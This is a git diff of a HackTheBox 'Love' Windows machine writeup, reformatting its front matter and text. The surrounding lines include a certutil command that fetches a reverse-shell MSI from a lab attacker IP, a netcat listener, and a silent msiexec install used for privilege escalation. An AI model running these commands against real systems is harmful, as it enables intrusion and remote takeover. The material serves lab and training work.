@@ -1,23 +1,9 @@
 ---
 description: >-
-  Love HackTheBox Easy Windows machine writeup covering SQL injection (SQLI), Server Side
-  Request Forgery (SSRF), File Upload Abuse, Exploiting Voting System, with practical
-  enumeration, exploitation, foothold, and privilege escalation notes.
+  Love HackTheBox Easy Windows machine writeup covering SQL injection (SQLI),
+  Server Side Request Forgery (SSRF), File Upload Abuse, Exploiting Voting
+  System, with practical enumeration, exploitation, f
 icon: windows
-tags:
-  - ctf-writeup
-  - hackthebox
-  - hackthebox-machine
-  - windows
-  - easy
-  - love
-  - sql-injection-sqli
-  - server-side-request-forgery-ssrf
-  - file-upload-abuse
-  - exploiting-voting-system
-  - abusing-alwaysinstallelevated-msiexec-msi-file
-  - penetration-testing
-  - privilege-escalation
 layout:
   width: default
   title:
@@ -36,6 +22,20 @@ layout:
     visible: false
   actions:
     visible: true
+tags:
+  - ctf-writeup
+  - hackthebox
+  - hackthebox-machine
+  - windows
+  - easy
+  - love
+  - sql-injection-sqli
+  - server-side-request-forgery-ssrf
+  - file-upload-abuse
+  - exploiting-voting-system
+  - abusing-alwaysinstallelevated-msiexec-msi-file
+  - penetration-testing
+  - privilege-escalation
 ---
 
 # Love HackTheBox Writeup
@@ -130,7 +130,7 @@ Note: Outside, the message " You don't have permission to access this resource."
 
 <figure><img src="../../../.gitbook/assets/image (1226).png" alt="" width="563"><figcaption></figcaption></figure>
 
-### **2. Vulnerability SQL Injection (**[**SQLi**](../../../web/sql-injection)**) :**
+### **2. Vulnerability SQL Injection (**[**SQLi**](../../../web/sql-injection/)**) :**
 
 With `searchsploit` we look for specific Voting System vulnerabilities and find the following payload:
 
@@ -260,15 +260,13 @@ certutil.exe -f -urlcache -split http://10.10.14.10/reverse.msi reverse.msi
 
 <figure><img src="../../../.gitbook/assets/image (2333).png" alt=""><figcaption></figcaption></figure>
 
-**Listen to port 443**/
-Before running the `.msi` file, we must listen to the port we have specified. Let's use `nc` (netcat) for this:
+**Listen to port 443**/ Before running the `.msi` file, we must listen to the port we have specified. Let's use `nc` (netcat) for this:
 
 ```powershell
 rlwrap nc -nlvp 443
 ```
 
-**Installation command execution**/
-Finally, we run the `.msi` file using `msiexec`, which triggers the silent installation:
+**Installation command execution**/ Finally, we run the `.msi` file using `msiexec`, which triggers the silent installation:
 
 ```powershell
 msiexec /quiet /qn /i reverse.msi
